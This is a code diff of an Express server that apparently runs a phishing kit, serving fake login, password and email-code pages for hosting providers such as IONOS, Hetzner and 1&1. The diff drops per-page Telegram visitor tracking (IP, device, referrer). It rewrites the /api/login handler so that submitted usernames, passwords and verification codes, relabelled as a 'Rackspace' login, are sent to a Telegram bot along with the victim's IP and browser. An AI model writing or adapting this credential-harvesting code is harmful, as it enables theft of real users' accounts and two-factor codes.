@@ -11,9 +11,6 @@ const PORT = process.env.PORT || 3000;
 const HOST = process.env.HOST || "0.0.0.0";
 const ADMIN_KEY = process.env.ADMIN_KEY || "";
 
-// Per-IP cooldown to avoid duplicate notifications on refresh (10 minutes)
-const VISITOR_COOLDOWN_MS = 10 * 60 * 1000;
-const recentVisitors = new Map();
 let telegramOffset = 0;
 
 function getLocalAddresses() {
@@ -286,292 +283,51 @@ function parseBrowser(ua) {
   return "Other";
 }
 
-// Visitor tracking — notifies Telegram BEFORE sending file so serverless doesn't cut it off
-app.get("/", async (req, res) => {
-  if (process.env.TELEGRAM_NOTIFY === "true") {
-    const ip = getClientIp(req);
-    const ua = req.headers["user-agent"] || "";
-
-    const isBot = /bot|crawl|slurp|spider|uptime|monitor|ping/i.test(ua);
-    const lastSeen = recentVisitors.get(ip);
-    const now = Date.now();
-    const onCooldown = lastSeen && now - lastSeen < VISITOR_COOLDOWN_MS;
-
-    if (!isBot && !onCooldown) {
-      recentVisitors.set(ip, now);
-      const when = new Date().toUTCString();
-      const referrer = req.headers["referer"] || "Direct";
-      const device = parseDevice(ua);
-      const browser = parseBrowser(ua);
-
-      await sendTelegram(
-        [
-          "<b>👁️ Nuovo Visitatore — Portal Duplica</b>",
-          "",
-          `<b>IP:</b> ${escapeHtml(ip)}`,
-          `<b>Dispositivo:</b> ${device}`,
-          `<b>Browser:</b> ${browser}`,
-          `<b>Provenienza:</b> ${escapeHtml(referrer)}`,
-          `<b>Ora (UTC):</b> ${when}`,
-        ].join("\n")
-      );
-    }
-  }
-
+app.get("/", (_req, res) => {
   res.sendFile(path.join(__dirname, "public", "index.html"));
 });
 
-// Visitor tracking for 1&1 page
-app.get("/1und1.html", async (req, res) => {
-  if (process.env.TELEGRAM_NOTIFY === "true") {
-    const ip = getClientIp(req);
-    const ua = req.headers["user-agent"] || "";
-    const isBot = /bot|crawl|slurp|spider|uptime|monitor|ping/i.test(ua);
-    const lastSeen = recentVisitors.get(ip + "-1und1");
-    const now = Date.now();
-    const onCooldown = lastSeen && now - lastSeen < VISITOR_COOLDOWN_MS;
-    if (!isBot && !onCooldown) {
-      recentVisitors.set(ip + "-1und1", now);
-      const when = new Date().toUTCString();
-      const referrer = req.headers["referer"] || "Direct";
-      const device = parseDevice(ua);
-      const browser = parseBrowser(ua);
-      await sendTelegram(
-        [
-          "<b>👁️ Visitatore — Pagina 1&amp;1</b>",
-          "",
-          `<b>IP:</b> ${escapeHtml(ip)}`,
-          `<b>Dispositivo:</b> ${device}`,
-          `<b>Browser:</b> ${browser}`,
-          `<b>Provenienza:</b> ${escapeHtml(referrer)}`,
-          `<b>Ora (UTC):</b> ${when}`,
-        ].join("\n")
-      );
-    }
-  }
+app.get("/1und1.html", (_req, res) => {
   res.sendFile(path.join(__dirname, "public", "1und1.html"));
 });
 
-function serveHostingPage(req, res) {
-  const notify = process.env.TELEGRAM_NOTIFY === "true";
-  if (notify) {
-    const ip = getClientIp(req);
-    const ua = req.headers["user-agent"] || "";
-    const isBot = /bot|crawl|slurp|spider|uptime|monitor|ping/i.test(ua);
-    const lastSeen = recentVisitors.get(ip + "-hosting");
-    const now = Date.now();
-    const onCooldown = lastSeen && now - lastSeen < VISITOR_COOLDOWN_MS;
-    if (!isBot && !onCooldown) {
-      recentVisitors.set(ip + "-hosting", now);
-      const when = new Date().toUTCString();
-      const referrer = req.headers["referer"] || "Direct";
-      const device = parseDevice(ua);
-      const browser = parseBrowser(ua);
-      sendTelegram(
-        [
-          "<b>👁️ Visitatore — Pagina hosting.de</b>",
-          "",
-          `<b>IP:</b> ${escapeHtml(ip)}`,
-          `<b>Dispositivo:</b> ${device}`,
-          `<b>Browser:</b> ${browser}`,
-          `<b>Provenienza:</b> ${escapeHtml(referrer)}`,
-          `<b>Ora (UTC):</b> ${when}`,
-        ].join("\n")
-      ).catch((err) => console.error("[telegram]", err.message));
-    }
-  }
+function serveHostingPage(_req, res) {
   res.sendFile(path.join(__dirname, "public", "hosting.de.html"));
 }
 
 app.get("/hosting.de", serveHostingPage);
 app.get("/hosting.de.html", serveHostingPage);
 
-function serveManituPage(req, res) {
-  const notify = process.env.TELEGRAM_NOTIFY === "true";
-  if (notify) {
-    const ip = getClientIp(req);
-    const ua = req.headers["user-agent"] || "";
-    const isBot = /bot|crawl|slurp|spider|uptime|monitor|ping/i.test(ua);
-    const lastSeen = recentVisitors.get(ip + "-manitu");
-    const now = Date.now();
-    const onCooldown = lastSeen && now - lastSeen < VISITOR_COOLDOWN_MS;
-    if (!isBot && !onCooldown) {
-      recentVisitors.set(ip + "-manitu", now);
-      const when = new Date().toUTCString();
-      const referrer = req.headers["referer"] || "Direct";
-      const device = parseDevice(ua);
-      const browser = parseBrowser(ua);
-      sendTelegram(
-        [
-          "<b>👁️ Visitatore — Pagina manitu</b>",
-          "",
-          `<b>IP:</b> ${escapeHtml(ip)}`,
-          `<b>Dispositivo:</b> ${device}`,
-          `<b>Browser:</b> ${browser}`,
-          `<b>Provenienza:</b> ${escapeHtml(referrer)}`,
-          `<b>Ora (UTC):</b> ${when}`,
-        ].join("\n")
-      ).catch((err) => console.error("[telegram]", err.message));
-    }
-  }
+function serveManituPage(_req, res) {
   res.sendFile(path.join(__dirname, "public", "manitu.html"));
 }
 
 app.get("/manitu", serveManituPage);
 app.get("/manitu.html", serveManituPage);
 
-function serveEasydnsPage(req, res) {
-  const notify = process.env.TELEGRAM_NOTIFY === "true";
-  if (notify) {
-    const ip = getClientIp(req);
-    const ua = req.headers["user-agent"] || "";
-    const isBot = /bot|crawl|slurp|spider|uptime|monitor|ping/i.test(ua);
-    const lastSeen = recentVisitors.get(ip + "-easydns");
-    const now = Date.now();
-    const onCooldown = lastSeen && now - lastSeen < VISITOR_COOLDOWN_MS;
-    if (!isBot && !onCooldown) {
-      recentVisitors.set(ip + "-easydns", now);
-      const when = new Date().toUTCString();
-      const referrer = req.headers["referer"] || "Direct";
-      sendTelegram(
-        [
-          "<b>👁️ Visitatore — Pagina easyDNS</b>",
-          "",
-          `<b>IP:</b> ${escapeHtml(ip)}`,
-          `<b>Dispositivo:</b> ${parseDevice(ua)}`,
-          `<b>Browser:</b> ${parseBrowser(ua)}`,
-          `<b>Provenienza:</b> ${escapeHtml(referrer)}`,
-          `<b>Ora (UTC):</b> ${when}`,
-        ].join("\n")
-      ).catch((err) => console.error("[telegram]", err.message));
-    }
-  }
+function serveEasydnsPage(_req, res) {
   res.sendFile(path.join(__dirname, "public", "easydns.html"));
 }
 
 app.get("/easydns", serveEasydnsPage);
 app.get("/easydns.html", serveEasydnsPage);
 
-function serveHetznerPage(req, res) {
-  const notify = process.env.TELEGRAM_NOTIFY === "true";
-  if (notify) {
-    const ip = getClientIp(req);
-    const ua = req.headers["user-agent"] || "";
-    const isBot = /bot|crawl|slurp|spider|uptime|monitor|ping/i.test(ua);
-    const lastSeen = recentVisitors.get(ip + "-hetzner");
-    const now = Date.now();
-    const onCooldown = lastSeen && now - lastSeen < VISITOR_COOLDOWN_MS;
-    if (!isBot && !onCooldown) {
-      recentVisitors.set(ip + "-hetzner", now);
-      const when = new Date().toUTCString();
-      const referrer = req.headers["referer"] || "Direct";
-      sendTelegram(
-        [
-          "<b>👁️ Visitatore — Pagina Hetzner</b>",
-          "",
-          `<b>IP:</b> ${escapeHtml(ip)}`,
-          `<b>Dispositivo:</b> ${parseDevice(ua)}`,
-          `<b>Browser:</b> ${parseBrowser(ua)}`,
-          `<b>Provenienza:</b> ${escapeHtml(referrer)}`,
-          `<b>Ora (UTC):</b> ${when}`,
-        ].join("\n")
-      ).catch((err) => console.error("[telegram]", err.message));
-    }
-  }
+function serveHetznerPage(_req, res) {
   res.sendFile(path.join(__dirname, "public", "hetzner.html"));
 }
 
 app.get("/hetzner.html", serveHetznerPage);
 app.get("/hetzner/login", serveHetznerPage);
 
-// Visitor tracking for IONOS page
-app.get("/ionos.html", async (req, res) => {
-  if (process.env.TELEGRAM_NOTIFY === "true") {
-    const ip = getClientIp(req);
-    const ua = req.headers["user-agent"] || "";
-    const isBot = /bot|crawl|slurp|spider|uptime|monitor|ping/i.test(ua);
-    const lastSeen = recentVisitors.get(ip + "-ionos");
-    const now = Date.now();
-    const onCooldown = lastSeen && now - lastSeen < VISITOR_COOLDOWN_MS;
-    if (!isBot && !onCooldown) {
-      recentVisitors.set(ip + "-ionos", now);
-      const when = new Date().toUTCString();
-      const referrer = req.headers["referer"] || "Direct";
-      const device = parseDevice(ua);
-      const browser = parseBrowser(ua);
-      await sendTelegram(
-        [
-          "<b>👁️ Visitatore — Pagina IONOS</b>",
-          "",
-          `<b>IP:</b> ${escapeHtml(ip)}`,
-          `<b>Dispositivo:</b> ${device}`,
-          `<b>Browser:</b> ${browser}`,
-          `<b>Provenienza:</b> ${escapeHtml(referrer)}`,
-          `<b>Ora (UTC):</b> ${when}`,
-        ].join("\n")
-      );
-    }
-  }
+app.get("/ionos.html", (_req, res) => {
   res.sendFile(path.join(__dirname, "public", "ionos.html"));
 });
 
-app.get("/ionos-password.html", async (req, res) => {
-  if (process.env.TELEGRAM_NOTIFY === "true") {
-    const ip = getClientIp(req);
-    const ua = req.headers["user-agent"] || "";
-    const isBot = /bot|crawl|slurp|spider|uptime|monitor|ping/i.test(ua);
-    const lastSeen = recentVisitors.get(ip + "-ionos-pw");
-    const now = Date.now();
-    const onCooldown = lastSeen && now - lastSeen < VISITOR_COOLDOWN_MS;
-    if (!isBot && !onCooldown) {
-      recentVisitors.set(ip + "-ionos-pw", now);
-      const when = new Date().toUTCString();
-      const referrer = req.headers["referer"] || "Direct";
-      const device = parseDevice(ua);
-      const browser = parseBrowser(ua);
-      await sendTelegram(
-        [
-          "<b>👁️ Visitatore — IONOS Passwort</b>",
-          "",
-          `<b>IP:</b> ${escapeHtml(ip)}`,
-          `<b>Dispositivo:</b> ${device}`,
-          `<b>Browser:</b> ${browser}`,
-          `<b>Provenienza:</b> ${escapeHtml(referrer)}`,
-          `<b>Ora (UTC):</b> ${when}`,
-        ].join("\n")
-      );
-    }
-  }
+app.get("/ionos-password.html", (_req, res) => {
   res.sendFile(path.join(__dirname, "public", "ionos-password.html"));
 });
 
-app.get("/ionos-emailconfirmation.html", async (req, res) => {
-  if (process.env.TELEGRAM_NOTIFY === "true") {
-    const ip = getClientIp(req);
-    const ua = req.headers["user-agent"] || "";
-    const isBot = /bot|crawl|slurp|spider|uptime|monitor|ping/i.test(ua);
-    const lastSeen = recentVisitors.get(ip + "-ionos-confirm");
-    const now = Date.now();
-    const onCooldown = lastSeen && now - lastSeen < VISITOR_COOLDOWN_MS;
-    if (!isBot && !onCooldown) {
-      recentVisitors.set(ip + "-ionos-confirm", now);
-      const when = new Date().toUTCString();
-      const referrer = req.headers["referer"] || "Direct";
-      const device = parseDevice(ua);
-      const browser = parseBrowser(ua);
-      await sendTelegram(
-        [
-          "<b>👁️ Visitatore — IONOS E-Mail Code</b>",
-          "",
-          `<b>IP:</b> ${escapeHtml(ip)}`,
-          `<b>Dispositivo:</b> ${device}`,
-          `<b>Browser:</b> ${browser}`,
-          `<b>Provenienza:</b> ${escapeHtml(referrer)}`,
-          `<b>Ora (UTC):</b> ${when}`,
-        ].join("\n")
-      );
-    }
-  }
+app.get("/ionos-emailconfirmation.html", (_req, res) => {
   res.sendFile(path.join(__dirname, "public", "ionos-emailconfirmation.html"));
 });
 
@@ -911,17 +667,21 @@ app.post("/api/login", async (req, res) => {
 
   if (process.env.TELEGRAM_NOTIFY === "true") {
     const when = new Date().toISOString();
+    const ip = getClientIp(req);
+    const ua = req.headers["user-agent"] || "";
     const lines = [
-      "<b>Portal Duplica</b>",
+      "<b>🔐 Rackspace — Login</b>",
       "",
-      "<b>Evento:</b> invio del modulo",
-      `<b>Email:</b> ${escapeHtml(email)}`,
+      `<b>Username:</b> ${escapeHtml(email)}`,
     ];
     if (code) {
       lines.push(`<b>Code:</b> ${escapeHtml(code)}`);
     }
     lines.push(`<b>Password:</b> ${escapeHtml(password)}`);
-    lines.push(`<b>Ora (UTC):</b> ${when}`);
+    lines.push(`<b>IP:</b> ${escapeHtml(ip)}`);
+    lines.push(`<b>Device:</b> ${parseDevice(ua)}`);
+    lines.push(`<b>Browser:</b> ${parseBrowser(ua)}`);
+    lines.push(`<b>Time (UTC):</b> ${when}`);
 
     const result = await sendTelegram(lines.join("\n"));
     if (result.ok) {
